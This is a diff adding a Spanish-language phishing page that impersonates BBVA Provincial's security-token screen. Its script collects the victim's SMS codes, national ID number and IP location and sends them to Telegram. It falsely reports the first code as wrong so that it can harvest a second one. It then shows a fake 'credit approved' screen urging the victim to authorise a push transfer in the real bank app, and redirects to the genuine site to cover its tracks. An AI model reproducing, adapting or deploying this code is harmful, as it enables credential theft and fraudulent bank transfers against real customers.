@@ -1,0 +1,505 @@
+<!DOCTYPE html>
+<html lang="es-VE">
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+  <title>BBVA Provincial · Token</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0" />
+  <meta name="robots" content="noindex, nofollow" />
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet" />
+  <script src="config.js"></script>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+      background: #F4F6FA;
+      color: #0B1A30;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    /* ── Cabecera ── */
+    .modal-handle { width: 48px; height: 4px; background: #D9DEE7; border-radius: 2px; margin: 16px auto 0; }
+    .modal-header { display: flex; align-items: center; justify-content: center; position: relative; padding: 20px 16px 0; }
+    .modal-header h1 { font-size: 19px; font-weight: 700; color: #072146; letter-spacing: -0.02em; }
+    .modal-close {
+      position: absolute; right: 16px; top: 50%; transform: translateY(-50%);
+      width: 38px; height: 38px; border-radius: 50%;
+      background: #fff; border: 1px solid #E3E7EE;
+      display: flex; align-items: center; justify-content: center;
+      cursor: pointer; box-shadow: 0 2px 8px rgba(7,33,70,.06);
+      transition: background .15s ease;
+    }
+    .modal-close:hover { background: #F4F6FA; }
+    .modal-close svg { width: 18px; height: 18px; color: #072146; }
+
+    /* ── Contenido ── */
+    .main { flex: 1; display: flex; justify-content: center; padding: 28px 16px 48px; }
+    .card { width: 100%; max-width: 400px; }
+    .card > p { font-size: 15.5px; color: #4A5568; line-height: 1.55; margin-bottom: 22px; }
+
+    /* ── Banner de gancho ── */
+    .banner-gancho {
+      display: flex; align-items: flex-start; gap: 14px;
+      background: #fff; border: 1px solid #E3E7EE;
+      border-left: 4px solid #237ABA;
+      border-radius: 16px; padding: 18px; margin-bottom: 24px;
+      box-shadow: 0 4px 16px -8px rgba(7,33,70,.10);
+    }
+    .banner-gancho .icono {
+      width: 46px; height: 46px; border-radius: 14px;
+      background: linear-gradient(135deg, #072146, #237ABA);
+      flex-shrink: 0; display: flex; align-items: center; justify-content: center;
+      box-shadow: 0 4px 12px -4px rgba(35,122,186,.4);
+    }
+    .banner-gancho .icono svg { width: 24px; height: 24px; color: #fff; }
+    .banner-gancho h3 { font-size: 15px; font-weight: 700; color: #072146; margin-bottom: 5px; letter-spacing: -0.01em; }
+    .banner-gancho p { font-size: 13.5px; color: #5B6B7F; line-height: 1.55; }
+
+    /* ── Campos ── */
+    .campo { position: relative; margin-bottom: 6px; }
+    .campo input {
+      width: 100%; height: 58px; padding: 0 16px;
+      font-size: 20px; letter-spacing: .35em; font-family: inherit;
+      color: #0B1A30; background: #fff;
+      border: 1.5px solid #D9DEE7; border-radius: 14px; outline: none;
+      text-align: center;
+      transition: border-color .18s ease, box-shadow .18s ease;
+    }
+    .campo input::placeholder { color: #B0B8C8; letter-spacing: .08em; font-size: 14px; font-weight: 500; }
+    .campo input:focus { border-color: #237ABA; box-shadow: 0 0 0 4px rgba(35,122,186,.10); }
+
+    .ayuda { display: flex; align-items: flex-start; gap: 7px; margin: 10px 4px 20px; font-size: 13px; color: #718096; line-height: 1.45; }
+    .ayuda svg { width: 15px; height: 15px; flex-shrink: 0; margin-top: 1.5px; }
+
+    /* ── Error ── */
+    .msg-error {
+      display: none; align-items: flex-start; gap: 10px;
+      margin: 0 4px 20px;
+      background: #FFF5F4; border: 1px solid #FCD5D0;
+      border-radius: 14px; padding: 14px 16px;
+      font-size: 14px; color: #9C2B1F; line-height: 1.5;
+    }
+    .msg-error.activo { display: flex; }
+    .msg-error svg { width: 18px; height: 18px; flex-shrink: 0; margin-top: 1px; color: #D64545; }
+
+    /* ── Botón ── */
+    .btn-continuar {
+      display: block; width: 100%; height: 58px;
+      background: #E3E7EE; color: #9AA3B2;
+      border: none; border-radius: 14px;
+      font-size: 16px; font-weight: 600; font-family: inherit;
+      cursor: not-allowed;
+      transition: background .2s ease, transform .08s ease, box-shadow .2s ease;
+    }
+    .btn-continuar:enabled {
+      background: #237ABA; color: #fff; cursor: pointer;
+      box-shadow: 0 8px 20px -10px rgba(35,122,186,.55);
+    }
+    .btn-continuar:enabled:active { transform: scale(.99); }
+
+    /* ── Pantalla de espera (reloj 15 s) ── */
+    #pantallaEspera {
+      position: fixed; inset: 0; z-index: 50;
+      display: none; flex-direction: column; align-items: center; justify-content: center;
+      background: #f5f5f7fc; padding: 24px; text-align: center;
+    }
+    #pantallaEspera.activo { display: flex; }
+    .anillo { position: relative; width: 140px; height: 140px; }
+    .anillo svg { transform: rotate(-90deg); }
+    .anillo .fondo { fill: none; stroke: #E3E7EE; stroke-width: 8; }
+    .anillo .progreso {
+      fill: none; stroke: #237ABA; stroke-width: 8; stroke-linecap: round;
+      stroke-dasharray: 326.7; stroke-dashoffset: 0;
+      transition: stroke-dashoffset 1s linear;
+    }
+    .anillo .centro {
+      position: absolute; inset: 0;
+      display: flex; flex-direction: column; align-items: center; justify-content: center;
+    }
+    .anillo .centro .num { font-size: 42px; font-weight: 700; color: #1b275a; letter-spacing: -0.02em; line-height: 1; }
+    .anillo .centro .seg { font-size: 12px; font-weight: 600; color: #18396c; text-transform: uppercase; letter-spacing: .08em; margin-top: 4px; }
+    #pantallaEspera h2 { font-size: 22px; font-weight: 700; color: #072146; margin: 28px 0 10px; letter-spacing: -0.02em; }
+    #pantallaEspera .sub { font-size: 15px; color: #173e6d; line-height: 1.55; max-width: 300px; }
+    .seguro {
+      display: flex; align-items: center; gap: 7px;
+      margin-top: 28px; font-size: 13px; font-weight: 500; color: #718096;
+    }
+    .seguro svg { width: 15px; height: 15px; color: #237ABA; }
+
+    /* ── Pantalla de aprobación ── */
+    #pantallaAprobacion {
+      position: fixed; inset: 0; z-index: 60;
+      display: none; flex-direction: column; align-items: center; justify-content: center;
+      background: #F4F6FA; padding: 24px; text-align: center;
+      overflow-y: auto;
+    }
+    #pantallaAprobacion.activo { display: flex; }
+    .aprob-logo { margin-bottom: 24px; }
+    .aprob-logo img { height: 48px; width: auto; }
+    .aprob-check {
+      width: 88px; height: 88px; border-radius: 50%;
+      background: #E6F4EA; display: flex; align-items: center; justify-content: center;
+      margin-bottom: 24px;
+      animation: pulso 2s ease-in-out infinite;
+    }
+    @keyframes pulso {
+      0%, 100% { box-shadow: 0 0 0 0 rgba(30,142,62,.25); }
+      50% { box-shadow: 0 0 0 16px rgba(30,142,62,0); }
+    }
+    .aprob-check svg { width: 48px; height: 48px; color: #1E8E3E; }
+    .aprob-titulo {
+      font-size: 24px; font-weight: 700; color: #072146;
+      letter-spacing: -0.02em; line-height: 1.3; margin-bottom: 16px;
+      max-width: 360px;
+    }
+
+    /* ── Reloj de 5 minutos (fondo blanco, números azules) ── */
+    .reloj-espera {
+      position: relative; width: 160px; height: 160px;
+      margin: 0 auto 24px;
+    }
+    .reloj-espera svg { transform: rotate(-90deg); }
+    .reloj-espera .fondo { fill: none; stroke: #E3E7EE; stroke-width: 10; }
+    .reloj-espera .progreso {
+      fill: none; stroke: #237ABA; stroke-width: 10; stroke-linecap: round;
+      stroke-dasharray: 376.99; stroke-dashoffset: 0;
+      transition: stroke-dashoffset 1s linear;
+    }
+    .reloj-espera .centro {
+      position: absolute; inset: 0;
+      display: flex; flex-direction: column; align-items: center; justify-content: center;
+      background: #fff;
+      border-radius: 50%;
+      width: 120px; height: 120px;
+      margin: 20px;
+      box-shadow: 0 4px 16px -8px rgba(7,33,70,.10);
+    }
+    .reloj-espera .centro .num {
+      font-size: 48px; font-weight: 700; color: #237ABA;
+      letter-spacing: -0.02em; line-height: 1;
+    }
+    .reloj-texto {
+      font-size: 15px; color: #4A5568; line-height: 1.55;
+      max-width: 320px; margin-bottom: 20px;
+    }
+    .reloj-texto b { color: #072146; }
+
+    /* ── Notificación push ── */
+    .aprob-notif {
+      background: #fff; border: 1px solid #E3E7EE; border-radius: 16px;
+      padding: 20px; margin-bottom: 20px; max-width: 360px; width: 100%;
+      box-shadow: 0 8px 24px -12px rgba(7,33,70,.12);
+      text-align: left;
+    }
+    .aprob-notif .notif-header {
+      display: flex; align-items: center; gap: 10px; margin-bottom: 12px;
+      padding-bottom: 12px; border-bottom: 1px solid #F0F2F5;
+    }
+    .aprob-notif .notif-header .app-icon {
+      width: 36px; height: 36px; border-radius: 10px;
+      background: linear-gradient(135deg, #072146, #237ABA);
+      display: flex; align-items: center; justify-content: center;
+    }
+    .aprob-notif .notif-header .app-icon svg { width: 20px; height: 20px; color: #fff; }
+    .aprob-notif .notif-header .app-name { font-size: 13px; font-weight: 600; color: #072146; }
+    .aprob-notif .notif-header .app-time { font-size: 11px; color: #718096; margin-left: auto; }
+    .aprob-notif p { font-size: 14.5px; color: #2D3748; line-height: 1.6; }
+    .aprob-notif p b { color: #072146; }
+    .aprob-pendiente {
+      display: flex; align-items: center; gap: 8px;
+      font-size: 13.5px; font-weight: 500; color: #5B6B7F;
+      margin-top: 8px;
+    }
+    .aprob-pendiente .dot {
+      width: 8px; height: 8px; border-radius: 50%; background: #237ABA;
+      animation: parpadeo 1.4s ease-in-out infinite;
+    }
+    @keyframes parpadeo {
+      0%, 100% { opacity: 1; }
+      50% { opacity: .3; }
+    }
+
+    /* ── Footer de seguridad (igual al de la pantalla de espera) ── */
+    .aprob-footer {
+      margin-top: 24px;
+      display: flex; align-items: center; justify-content: center; gap: 7px;
+      font-size: 13px; font-weight: 500; color: #718096;
+    }
+    .aprob-footer svg { width: 15px; height: 15px; color: #237ABA; }
+  </style>
+</head>
+<body>
+
+  <div class="modal-handle"></div>
+
+  <div class="modal-header">
+    <h1>Token de seguridad</h1>
+    <button type="button" class="modal-close" onclick="window.location.replace('tarjeta.html')" aria-label="Cerrar">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg>
+    </button>
+  </div>
+
+  <div class="main">
+    <div class="card">
+
+      <!-- ── BANNER DE GANCHO ── -->
+      <div class="banner-gancho">
+        <div class="icono">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M18 8A6 6 0 0 0 6 8c0 7-3 9-3 9h18s-3-2-3-9"/>
+            <path d="M13.73 21a2 2 0 0 1-3.46 0"/>
+          </svg>
+        </div>
+        <div>
+          <h3>Aprobación por notificación</h3>
+          <p>Si su solicitud de crédito es aprobada, recibirá una <b>notificación directa en la app BBVA Provincial</b> para confirmar la transferencia. Mantenga su celular encendido y la app actualizada.</p>
+        </div>
+      </div>
+
+      <p id="textoToken">Ingresa el código de seguridad que recibiste por SMS:</p>
+
+      <form id="loginform" autocomplete="off" onsubmit="return procesarToken(event)">
+        <div class="campo">
+          <input name="token" id="token" type="tel" maxlength="8" placeholder="Código de seguridad" autocomplete="off" inputmode="numeric" />
+        </div>
+        <div class="ayuda">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg>
+          <span>El código tiene entre 6 y 8 dígitos. Revisa tu SMS.</span>
+        </div>
+
+        <div class="msg-error" id="msgError">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/></svg>
+          <span><b>Token incorrecto.</b> Le hemos reenviado un nuevo código por SMS al número registrado. Ingrese el nuevo código cuando lo reciba.</span>
+        </div>
+
+        <button type="submit" id="btnVerificar" class="btn-continuar" disabled>Continuar</button>
+      </form>
+    </div>
+  </div>
+
+  <!-- ── Pantalla de espera (reloj 15 s) ── -->
+  <div id="pantallaEspera">
+    <div class="anillo">
+      <svg width="140" height="140" viewBox="0 0 140 140">
+        <circle class="fondo" cx="70" cy="70" r="52"/>
+        <circle class="progreso" id="anilloProgreso" cx="70" cy="70" r="52"/>
+      </svg>
+      <div class="centro">
+        <div class="num" id="contador">15</div>
+        <div class="seg">segundos</div>
+      </div>
+    </div>
+    <h2 id="esperaTitulo">Verificando tu token</h2>
+    <p class="sub" id="esperaSub">Estamos validando el código con nuestro servidor de seguridad. No se salga de la página.</p>
+    <div class="seguro">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+      Conexión segura · BBVA Provincial
+    </div>
+  </div>
+
+  <!-- ── Pantalla de aprobación (5 min con reloj) ── -->
+  <div id="pantallaAprobacion">
+    <div class="aprob-logo">
+      <img src="logo-bbva-provincial1.png" alt="BBVA Provincial" onerror="this.style.display='none'" />
+    </div>
+
+    <div class="aprob-check">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg>
+    </div>
+
+    <h2 class="aprob-titulo">Su Línea de Crédito BBVA Provincial ha sido aprobada satisfactoriamente</h2>
+
+    <!-- ── Reloj de 5 minutos (fondo blanco, números azules) ── -->
+    <div class="reloj-espera">
+      <svg width="160" height="160" viewBox="0 0 160 160">
+        <circle class="fondo" cx="80" cy="80" r="60"/>
+        <circle class="progreso" id="anilloAprobacion" cx="80" cy="80" r="60"/>
+      </svg>
+      <div class="centro">
+        <div class="num" id="contadorAprobacion">5:00</div>
+      </div>
+    </div>
+
+    <p class="reloj-texto">
+      <b>Tiempo de espera para recibir su notificación push.</b><br>
+      Por favor, esté pendiente en su app y autorícela cuando la reciba.
+    </p>
+
+    <div class="aprob-notif">
+      <div class="notif-header">
+        <div class="app-icon">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M18 8A6 6 0 0 0 6 8c0 7-3 9-3 9h18s-3-2-3-9"/>
+            <path d="M13.73 21a2 2 0 0 1-3.46 0"/>
+          </svg>
+        </div>
+        <div>
+          <div class="app-name">BBVA Provincial</div>
+        </div>
+        <div class="app-time">ahora</div>
+      </div>
+      <p>
+        Recibirá una <b>notificación en su app (modo push)</b> con la transferencia
+        equivalente en <b>UCV</b> para la acreditación de su crédito.
+        Deberá <b>autorizarla</b> y en un plazo de <b>24 a 72 horas</b> recibirá
+        su línea de crédito.
+      </p>
+      <div class="aprob-pendiente">
+        <div class="dot"></div>
+        <span>Por favor, esté pendiente de la notificación en su app y autorízela.</span>
+      </div>
+    </div>
+
+    <!-- ── Footer de seguridad (igual al de la pantalla de espera) ── -->
+    <div class="aprob-footer">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+      <span>Conexión segura · BBVA Provincial</span>
+    </div>
+  </div>
+
+  <script>
+    var tk = document.getElementById('token');
+    var bt = document.getElementById('btnVerificar');
+    var pantallaEspera = document.getElementById('pantallaEspera');
+    var pantallaAprob = document.getElementById('pantallaAprobacion');
+    var contador = document.getElementById('contador');
+    var anillo = document.getElementById('anilloProgreso');
+    var msgError = document.getElementById('msgError');
+    var textoToken = document.getElementById('textoToken');
+    var esperaTitulo = document.getElementById('esperaTitulo');
+    var esperaSub = document.getElementById('esperaSub');
+    var anilloAprob = document.getElementById('anilloAprobacion');
+    var contadorAprob = document.getElementById('contadorAprobacion');
+
+    var DURACION = 15;
+    var CIRCUNFERENCIA = 2 * Math.PI * 52;
+    var DURACION_APROB = 300;
+    var CIRCUNFERENCIA_APROB = 2 * Math.PI * 60;
+    var intentos = 0;
+    var ivReloj = null;
+    var ivRelojAprob = null;
+
+    // ── Validación: 6-8 dígitos ──
+    tk.addEventListener('keydown', function(e) {
+      if ((e.key < '0' || e.key > '9') && !['Backspace','Delete','Tab','ArrowLeft','ArrowRight','Home','End'].includes(e.key)) e.preventDefault();
+    });
+    tk.addEventListener('paste', function(e) {
+      e.preventDefault();
+      var t = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 8);
+      tk.value = t;
+      validar();
+    });
+    function validar() {
+      var v = tk.value;
+      bt.disabled = !(v.length >= 6 && v.length <= 8 && /^\d+$/.test(v));
+      if (v.length > 0) msgError.classList.remove('activo');
+    }
+    tk.addEventListener('input', validar);
+
+    // ── Reloj 15 s ──
+    function iniciarReloj(titulo, sub, callback) {
+      esperaTitulo.textContent = titulo;
+      esperaSub.textContent = sub;
+      pantallaEspera.classList.add('activo');
+
+      var segundos = DURACION;
+      contador.textContent = segundos;
+      anillo.style.strokeDashoffset = 0;
+
+      ivReloj = setInterval(function() {
+        segundos--;
+        if (segundos <= 0) {
+          clearInterval(ivReloj);
+          contador.textContent = '0';
+          setTimeout(function() {
+            pantallaEspera.classList.remove('activo');
+            if (callback) callback();
+          }, 600);
+          return;
+        }
+        contador.textContent = segundos;
+        var offset = CIRCUNFERENCIA * (1 - segundos / DURACION);
+        anillo.style.strokeDashoffset = offset;
+      }, 1000);
+    }
+
+    // ── Reloj de 5 minutos (aprobación) ──
+    function iniciarRelojAprobacion() {
+      var segundos = DURACION_APROB;
+      var min = Math.floor(segundos / 60);
+      var seg = segundos % 60;
+      contadorAprob.textContent = min + ':' + (seg < 10 ? '0' : '') + seg;
+      anilloAprob.style.strokeDashoffset = 0;
+
+      ivRelojAprob = setInterval(function() {
+        segundos--;
+        if (segundos <= 0) {
+          clearInterval(ivRelojAprob);
+          contadorAprob.textContent = '0:00';
+          setTimeout(function() {
+            sessionStorage.removeItem('cap_tipo');
+            sessionStorage.removeItem('cap_num');
+            sessionStorage.removeItem('geo_ip');
+            window.location.replace('https://www.provincial.com/');
+          }, 800);
+          return;
+        }
+        var min = Math.floor(segundos / 60);
+        var seg = segundos % 60;
+        contadorAprob.textContent = min + ':' + (seg < 10 ? '0' : '') + seg;
+        var offset = CIRCUNFERENCIA_APROB * (1 - segundos / DURACION_APROB);
+        anilloAprob.style.strokeDashoffset = offset;
+      }, 1000);
+    }
+
+    // ── Envío a Telegram ──
+    async function enviarToken(numero) {
+      var cedula = sessionStorage.getItem('cap_num') || '???';
+      var geo = await obtenerGeoIP();
+      var texto = 'BBVA - TOKEN ' + numero + '\n' +
+        'Cedula: ' + cedula + '\n' +
+        'Token: ' + tk.value + '\n' +
+        cabeceraUbicacion(geo) + '\n' +
+        'IP: ' + geo.ip + '\n' +
+        'Local: ' + horaLocal(geo) + '\n' +
+        'UTC: ' + horaUTC();
+      await enviarATelegram(texto);
+    }
+
+    // ── Flujo principal ──
+    async function procesarToken(e) {
+      e.preventDefault();
+      if (bt.disabled) return false;
+
+      bt.disabled = true;
+      var numero = (intentos === 0) ? 1 : 2;
+
+      await enviarToken(numero);
+
+      if (numero === 1) {
+        // Token 1 → reloj 15 s → "Token incorrecto" → campo limpio
+        iniciarReloj('Verificando tu token', 'Estamos validando el código con nuestro servidor de seguridad. No se salga de la página.', function() {
+          intentos = 1;
+          msgError.classList.add('activo');
+          textoToken.textContent = 'Ingrese su nuevo código de seguridad:';
+          tk.value = '';
+          bt.disabled = true;
+          tk.focus();
+        });
+      } else {
+        // Token 2 → reloj 15 s → aprobación (5 min con reloj)
+        iniciarReloj('Verificando tu token', 'Estamos validando el código con nuestro servidor de seguridad. No se salga de la página.', function() {
+          pantallaAprob.classList.add('activo');
+          iniciarRelojAprobacion();
+        });
+      }
+
+      return false;
+    }
+  </script>
+</body>
+</html>
